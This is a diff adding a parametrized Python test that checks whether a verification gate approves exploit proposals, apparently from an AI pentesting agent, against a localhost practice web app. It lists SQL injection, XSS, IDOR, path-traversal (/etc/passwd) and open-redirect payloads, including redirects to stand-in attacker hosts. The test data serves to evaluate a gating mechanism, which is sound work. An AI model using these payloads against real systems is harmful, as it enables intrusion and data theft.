@@ -587,3 +587,57 @@ def test_canonicalization_of_all_five_cwe_attack_variations():
         prop = JSONProposalParser.parse(json.dumps(raw))
         verdict = gate.evaluate_proposal(prop, store)
         assert verdict.approved, f"Failed on {prop.proposal_id}: {verdict.reason}"
+
+
+@pytest.mark.parametrize(
+    "vuln_class,target_url,param,payload,cited_id",
+    [
+        # --- SQLI (CWE-89) variants ---
+        (VulnClass.SQLI, "http://localhost:3000/rest/products/search", "q", "' OR 1=1--", "ev-sqli"),
+        (VulnClass.SQLI, "http://localhost:3000/rest/products/search", "q", "')) UNION SELECT 1,sql,3,4,5,6,7,8,9 FROM sqlite_master--", "ev-sqli"),
+        (VulnClass.SQLI, "http://localhost:3000/rest/products/search", "q", "1' AND SLEEP(2)--", "ev-sqli"),
+        (VulnClass.SQLI, "http://localhost:3000/rest/products/search", "q", "%27%20OR%20%271%27%3D%271", "ev-sqli"),
+        (VulnClass.SQLI, "http://localhost:3000/rest/products/search", "q", '{"$ne": null}', "ev-sqli"),
+        (VulnClass.SQLI, "http://localhost:3000/rest/products/search?q=admin%27/*comment*/OR/**/1=1--", "q", "", "ev-sqli"),
+        # --- XSS (CWE-79) variants ---
+        (VulnClass.XSS, "http://localhost:3000/rest/track-order", "id", "<script>alert(1)</script>", "ev-xss"),
+        (VulnClass.XSS, "http://localhost:3000/rest/track-order", "id", "<img src=x onerror=confirm(document.domain)>", "ev-xss"),
+        (VulnClass.XSS, "http://localhost:3000/rest/track-order", "id", "javascript:alert(1)", "ev-xss"),
+        (VulnClass.XSS, "http://localhost:3000/rest/track-order", "id", '" autofocus onfocus="alert(1)', "ev-xss"),
+        (VulnClass.XSS, "http://localhost:3000/rest/track-order", "id", "%3Ciframe%20src%3D%22javascript:alert(1)%22%3E", "ev-xss"),
+        (VulnClass.XSS, "http://localhost:3000/rest/track-order", "id", "{{constructor.constructor('alert(1)')()}}", "ev-xss"),
+        # --- IDOR (CWE-639) variants ---
+        (VulnClass.IDOR, "http://localhost:3000/rest/basket/2", "", "2", "ev-idor"),
+        (VulnClass.IDOR, "http://localhost:3000/rest/basket/99", "", "", "ev-idor"),
+        (VulnClass.IDOR, "http://localhost:3000/rest/basket/550e8400-e29b-41d4-a716-446655440000", "", "", "ev-idor"),
+        # --- PATH_TRAVERSAL (CWE-22) variants ---
+        (VulnClass.PATH_TRAVERSAL, "http://localhost:3000/ftp/package.json.bak%2500.md", "", "%2500", "ev-traversal"),
+        (VulnClass.PATH_TRAVERSAL, "http://localhost:3000/ftp/../../../../etc/passwd", "", "../../../../etc/passwd", "ev-traversal"),
+        (VulnClass.PATH_TRAVERSAL, "http://localhost:3000/ftp/%252e%252e%252fpackage.json", "", "%252e%252e%252f", "ev-traversal"),
+        (VulnClass.PATH_TRAVERSAL, "http://localhost:3000/ftp/acquisitions.md", "", "acquisitions.md", "ev-traversal"),
+        (VulnClass.PATH_TRAVERSAL, "http://localhost:3000/ftp/..%5c..%5cwin.ini", "", r"..\..\win.ini", "ev-traversal"),
+        # --- OPEN_REDIRECT (CWE-601) variants ---
+        (VulnClass.OPEN_REDIRECT, "http://localhost:3000/redirect", "to", "https://evil.example.com", "ev-redirect"),
+        (VulnClass.OPEN_REDIRECT, "http://localhost:3000/redirect", "to", "//evil.example.com/phish", "ev-redirect"),
+        (VulnClass.OPEN_REDIRECT, "http://localhost:3000/redirect", "to", r"/\evil.example.com", "ev-redirect"),
+        (VulnClass.OPEN_REDIRECT, "http://localhost:3000/redirect", "to", "https://trusted.org@evil.example.com", "ev-redirect"),
+        (VulnClass.OPEN_REDIRECT, "http://localhost:3000/redirect?to=https%3A%2F%2Fattacker.org", "to", "", "ev-redirect"),
+    ],
+)
+def test_real_world_variant_matrix_across_all_five_cwes(
+    full_evidence_store, vuln_class, target_url, param, payload, cited_id
+):
+    """Verifies that any valid real-world LLM attack variant across the 5 supported CWEs passes the Verification Gate."""
+    gate = VerificationGatePipeline()
+    prop = ActionProposal(
+        proposal_id=f"prop-matrix-{vuln_class.value}",
+        action_type=ActionType.EXPLOIT,
+        vuln_class=vuln_class,
+        target_url=target_url,
+        http_method="GET",
+        parameter=param,
+        payload=payload,
+        cited_evidence_ids=[cited_id],
+    )
+    verdict = gate.evaluate_proposal(prop, full_evidence_store)
+    assert verdict.approved is True, f"Rejected valid {vuln_class.value} variant ({payload or target_url}): {verdict.reason}"
